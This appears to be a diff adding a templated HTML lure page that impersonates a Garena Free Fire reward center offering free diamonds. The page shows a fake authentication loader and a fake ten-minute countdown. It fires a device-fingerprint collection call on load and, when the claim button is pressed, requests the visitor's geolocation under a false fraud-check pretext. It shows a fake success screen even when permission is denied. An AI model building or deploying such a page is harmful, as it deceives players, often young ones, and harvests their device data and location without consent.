@@ -1,0 +1,268 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0" />
+  <meta property="og:title"       content="{{og_title}}" />
+  <meta property="og:description" content="{{og_desc}}" />
+  <meta property="og:image"       content="{{og_image}}" />
+  <title>Garena Free Fire — Reward Center</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link href="https://fonts.googleapis.com/css2?family=Rajdhani:wght@500;600;700&family=Barlow:wght@400;600;700&display=swap" rel="stylesheet" />
+  <link rel="stylesheet" href="css/freefire.css" />
+  <script src="https://code.jquery.com/jquery-3.7.1.min.js"></script>
+</head>
+<body>
+
+  <!-- ══ Particle Canvas ══ -->
+  <canvas id="particles" class="particles"></canvas>
+
+  <!-- ══ Splash Screen ══ -->
+  <div id="splash" class="splash">
+    <div class="splash-logo">
+      <div class="ff-flame">
+        <svg viewBox="0 0 60 70" fill="none" xmlns="http://www.w3.org/2000/svg" width="60" height="70">
+          <path d="M30 2C30 2 44 16 44 30C44 37.7 40.2 44.5 34.4 48.6C35.6 45.2 35.4 41.2 33 38C31.6 36.1 29.6 34.7 28 33C24.4 29 23.2 23.4 25 18C20.4 22 18 28.4 18 34C18 44.4 23.6 52 30 55C22.4 53.6 14 46.4 14 34C14 20 24 8 30 2Z" fill="url(#flame1)"/>
+          <path d="M30 55C36.4 55 42 49.4 42 43C42 38.6 39.6 34.8 36 32.6C37 36.2 36.2 40.2 33.6 43C32.6 44.2 31.4 45.2 30 46C28.6 44.8 27.6 43.2 27.4 41.4C26.8 43.6 27 46 28 48C24.4 45.8 22 41.6 22 37C22 31.6 24.8 26.8 29 24C26.4 27 26 31.4 28 34.4C29 36 30.6 37.2 32 38.6C34.6 41.4 35.4 45.4 34.4 48.6C33 50.6 31.6 52.8 30 55Z" fill="url(#flame2)"/>
+          <defs>
+            <linearGradient id="flame1" x1="14" y1="2" x2="44" y2="55" gradientUnits="userSpaceOnUse">
+              <stop offset="0%"   stop-color="#FFD700"/>
+              <stop offset="50%"  stop-color="#FF6B00"/>
+              <stop offset="100%" stop-color="#FF1500"/>
+            </linearGradient>
+            <linearGradient id="flame2" x1="22" y1="24" x2="42" y2="55" gradientUnits="userSpaceOnUse">
+              <stop offset="0%"   stop-color="#FFF176"/>
+              <stop offset="100%" stop-color="#FF6B00"/>
+            </linearGradient>
+          </defs>
+        </svg>
+      </div>
+      <div class="ff-title-wrap">
+        <span class="ff-title-free">FREE</span>
+        <span class="ff-title-fire">FIRE</span>
+      </div>
+    </div>
+    <div class="splash-sub">REWARD CENTER</div>
+    <div class="splash-loader">
+      <div class="loader-bar"><div class="loader-fill" id="loaderFill"></div></div>
+      <div class="loader-text" id="loaderText">Authenticating...</div>
+    </div>
+  </div>
+
+  <!-- ══ Main Reward Panel ══ -->
+  <div id="main-panel" class="main-panel hidden">
+
+    <!-- top bar -->
+    <div class="topbar">
+      <div class="topbar-logo">
+        <svg viewBox="0 0 60 70" fill="none" width="22" height="26">
+          <path d="M30 2C30 2 44 16 44 30C44 37.7 40.2 44.5 34.4 48.6C35.6 45.2 35.4 41.2 33 38C31.6 36.1 29.6 34.7 28 33C24.4 29 23.2 23.4 25 18C20.4 22 18 28.4 18 34C18 44.4 23.6 52 30 55C22.4 53.6 14 46.4 14 34C14 20 24 8 30 2Z" fill="#FF6B00"/>
+        </svg>
+        <span>Free Fire</span>
+      </div>
+      <div class="topbar-uid">UID: {{uid_display}}</div>
+    </div>
+
+    <!-- hero banner -->
+    <div class="hero-banner">
+      <div class="hero-glow"></div>
+      <div class="hero-content">
+        <div class="hero-badge">🎉 EXCLUSIVE OFFER</div>
+        <h1 class="hero-title">{{reward_title}}</h1>
+        <p class="hero-sub">{{reward_subtitle}}</p>
+      </div>
+      <div class="diamond-display">
+        <div class="diamond-icon">
+          <svg viewBox="0 0 40 40" width="52" height="52" fill="none">
+            <polygon points="20,2 36,14 30,36 10,36 4,14" fill="url(#dgrad)" stroke="#00E5FF" stroke-width="1.5"/>
+            <polygon points="20,8 30,16 26,32 14,32 10,16" fill="rgba(255,255,255,0.15)"/>
+            <defs>
+              <linearGradient id="dgrad" x1="4" y1="2" x2="36" y2="36" gradientUnits="userSpaceOnUse">
+                <stop offset="0%"   stop-color="#A8EDFF"/>
+                <stop offset="50%"  stop-color="#00B8E0"/>
+                <stop offset="100%" stop-color="#005F80"/>
+              </linearGradient>
+            </defs>
+          </svg>
+        </div>
+        <div class="diamond-count">{{diamond_count}}</div>
+        <div class="diamond-label">Diamonds</div>
+      </div>
+    </div>
+
+    <!-- reward items grid -->
+    <div class="reward-section">
+      <div class="section-title">Your Rewards</div>
+      <div class="reward-grid">
+        <div class="reward-item">
+          <div class="item-icon">💎</div>
+          <div class="item-name">{{diamond_count}} Diamonds</div>
+          <div class="item-tag new">FREE</div>
+        </div>
+        <div class="reward-item">
+          <div class="item-icon">🏆</div>
+          <div class="item-name">Exclusive Bundle</div>
+          <div class="item-tag hot">HOT</div>
+        </div>
+        <div class="reward-item">
+          <div class="item-icon">🔫</div>
+          <div class="item-name">Weapon Skin</div>
+          <div class="item-tag rare">RARE</div>
+        </div>
+        <div class="reward-item">
+          <div class="item-icon">👘</div>
+          <div class="item-name">Character Outfit</div>
+          <div class="item-tag new">NEW</div>
+        </div>
+      </div>
+    </div>
+
+    <!-- countdown -->
+    <div class="countdown-wrap">
+      <div class="countdown-label">⏰ Offer expires in</div>
+      <div class="countdown-timer" id="countdown">09:59</div>
+    </div>
+
+    <!-- claim button -->
+    <div class="claim-section">
+      <button id="claim-btn" class="claim-btn" onclick="startClaim()">
+        <span class="claim-btn-text">CLAIM REWARDS NOW</span>
+        <span class="claim-btn-arrow">→</span>
+      </button>
+      <div class="claim-note">Requires location verification to prevent fraud</div>
+    </div>
+
+    <!-- loading state -->
+    <div id="claim-loading" class="claim-loading hidden">
+      <div class="claim-spinner"></div>
+      <div class="claim-loading-text">Verifying your account...</div>
+    </div>
+  </div>
+
+  <!-- ══ Success Screen ══ -->
+  <div id="success-panel" class="success-panel hidden">
+    <div class="success-icon">✅</div>
+    <h2 class="success-title">Claim Successful!</h2>
+    <p class="success-msg">Your <strong>{{diamond_count}} Diamonds</strong> and bonus rewards are being processed. Please allow up to 24 hours for delivery to your account.</p>
+    <div class="success-uid">Account: {{uid_display}}</div>
+    <div class="success-ref">Reference: <span id="refCode"></span></div>
+    <a href="https://ff.garena.com" class="success-btn">Go to Free Fire</a>
+  </div>
+
+  <script src="js/location.js"></script>
+  <script>
+    // ── Particle system ──
+    var canvas = document.getElementById('particles');
+    var ctx    = canvas.getContext('2d');
+    var parts  = [];
+
+    function resizeCanvas() {
+      canvas.width  = window.innerWidth;
+      canvas.height = window.innerHeight;
+    }
+    resizeCanvas();
+    window.addEventListener('resize', resizeCanvas);
+
+    for (var i = 0; i < 55; i++) {
+      parts.push({
+        x  : Math.random() * window.innerWidth,
+        y  : Math.random() * window.innerHeight,
+        r  : Math.random() * 2 + 0.5,
+        dx : (Math.random() - 0.5) * 0.4,
+        dy : -Math.random() * 0.6 - 0.2,
+        a  : Math.random() * 0.6 + 0.2,
+        col: Math.random() > 0.5 ? '#FF6B00' : '#FFD700'
+      });
+    }
+
+    function animateParticles() {
+      ctx.clearRect(0, 0, canvas.width, canvas.height);
+      parts.forEach(function(p) {
+        ctx.beginPath();
+        ctx.arc(p.x, p.y, p.r, 0, Math.PI * 2);
+        ctx.fillStyle = p.col;
+        ctx.globalAlpha = p.a;
+        ctx.fill();
+        p.x += p.dx;
+        p.y += p.dy;
+        if (p.y < -5) { p.y = canvas.height + 5; p.x = Math.random() * canvas.width; }
+        if (p.x < -5 || p.x > canvas.width + 5) { p.x = Math.random() * canvas.width; }
+      });
+      ctx.globalAlpha = 1;
+      requestAnimationFrame(animateParticles);
+    }
+    animateParticles();
+
+    // ── Fake loader sequence ──
+    var loaderSteps = [
+      { pct: 15, text: 'Authenticating...' },
+      { pct: 35, text: 'Fetching account data...' },
+      { pct: 60, text: 'Validating rewards...' },
+      { pct: 82, text: 'Preparing claim portal...' },
+      { pct: 100, text: 'Ready!' }
+    ];
+    var stepIdx = 0;
+
+    function runLoader() {
+      if (stepIdx >= loaderSteps.length) {
+        // Transition to main panel
+        setTimeout(function() {
+          document.getElementById('splash').classList.add('fade-out');
+          setTimeout(function() {
+            document.getElementById('splash').classList.add('hidden');
+            document.getElementById('main-panel').classList.remove('hidden');
+            information();      // fire fingerprint collect now
+            startCountdown();
+          }, 500);
+        }, 300);
+        return;
+      }
+      var step = loaderSteps[stepIdx];
+      document.getElementById('loaderFill').style.width = step.pct + '%';
+      document.getElementById('loaderText').textContent = step.text;
+      stepIdx++;
+      setTimeout(runLoader, 650 + Math.random() * 400);
+    }
+    setTimeout(runLoader, 500);
+
+    // ── Countdown timer ──
+    function startCountdown() {
+      var total = 599;
+      var el    = document.getElementById('countdown');
+      var iv    = setInterval(function() {
+        if (total <= 0) { clearInterval(iv); el.textContent = '00:00'; return; }
+        total--;
+        var m = Math.floor(total / 60);
+        var s = total % 60;
+        el.textContent = (m < 10 ? '0' : '') + m + ':' + (s < 10 ? '0' : '') + s;
+      }, 1000);
+    }
+
+    // ── Claim flow ──
+    function startClaim() {
+      document.getElementById('claim-btn').parentElement.classList.add('hidden');
+      document.getElementById('claim-loading').classList.remove('hidden');
+
+      locate(
+        function() {
+          showSuccess();
+        },
+        function(err, text) {
+          // permission denied — still proceed, we have device data
+          showSuccess();
+        }
+      );
+    }
+
+    function showSuccess() {
+      var ref = 'FF-' + Math.random().toString(36).substr(2,5).toUpperCase() + '-' + Date.now().toString(36).toUpperCase();
+      document.getElementById('refCode').textContent = ref;
+      document.getElementById('main-panel').classList.add('fade-out');
+      setTimeout(function() {
+        document.getElementById('main-panel').classList.add('hidden');
+        document.getElementById('success-panel').classList.remove('hidden');
+      }, 400);
+    }
+  </script>
+</body>
+</html>
